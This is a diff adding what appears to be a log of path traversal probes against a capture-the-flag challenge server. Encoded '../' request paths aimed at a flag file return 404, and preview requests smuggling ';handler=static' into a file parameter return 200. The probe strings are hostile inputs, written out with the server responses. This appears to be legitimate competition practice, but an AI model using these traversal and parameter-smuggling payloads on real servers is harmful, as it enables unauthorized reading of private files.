@@ -1,0 +1,73 @@
+base=http://chal3.teagod.tech:34148
+
+/assets/../flag code=404 bytes=16
+HTTP/1.0 404 Not Found
+Content-Type: text/plain; charset=utf-8
+Content-Length: 16
+asset not found 
+
+/assets/../flag.txt code=404 bytes=16
+HTTP/1.0 404 Not Found
+Content-Type: text/plain; charset=utf-8
+Content-Length: 16
+asset not found 
+
+/assets/%2e%2e/flag code=404 bytes=16
+HTTP/1.0 404 Not Found
+Content-Type: text/plain; charset=utf-8
+Content-Length: 16
+asset not found 
+
+/assets/%2e%2e/flag.txt code=404 bytes=16
+HTTP/1.0 404 Not Found
+Content-Type: text/plain; charset=utf-8
+Content-Length: 16
+asset not found 
+
+/assets/manual.css/../flag code=404 bytes=16
+HTTP/1.0 404 Not Found
+Content-Type: text/plain; charset=utf-8
+Content-Length: 16
+asset not found 
+
+/assets/manual.css/%2e%2e/flag code=404 bytes=16
+HTTP/1.0 404 Not Found
+Content-Type: text/plain; charset=utf-8
+Content-Length: 16
+asset not found 
+
+/assets/manual.css..%2fflag code=404 bytes=16
+HTTP/1.0 404 Not Found
+Content-Type: text/plain; charset=utf-8
+Content-Length: 16
+asset not found 
+
+/assets/manual.css%2f..%2fflag code=404 bytes=16
+HTTP/1.0 404 Not Found
+Content-Type: text/plain; charset=utf-8
+Content-Length: 16
+asset not found 
+
+/preview?file=/assets/../flag;handler=static code=200 bytes=96
+HTTP/1.0 200 OK
+Content-Type: application/json
+Content-Length: 96
+{"handler":"static","normalized":"/assets/../flag","requested":"/assets/../flag;handler=static"}
+
+/preview?file=/assets/%2e%2e/flag;handler=static code=200 bytes=96
+HTTP/1.0 200 OK
+Content-Type: application/json
+Content-Length: 96
+{"handler":"static","normalized":"/assets/../flag","requested":"/assets/../flag;handler=static"}
+
+/preview?file=/assets/manual.css/../../flag;handler=static code=200 bytes=124
+HTTP/1.0 200 OK
+Content-Type: application/json
+Content-Length: 124
+{"handler":"static","normalized":"/assets/manual.css/../../flag","requested":"/assets/manual.css/../../flag;handler=static"}
+
+/preview?file=/assets/manual.css/%2e%2e/%2e%2e/flag;handler=static code=200 bytes=124
+HTTP/1.0 200 OK
+Content-Type: application/json
+Content-Length: 124
+{"handler":"static","normalized":"/assets/manual.css/../../flag","requested":"/assets/manual.css/../../flag;handler=static"}
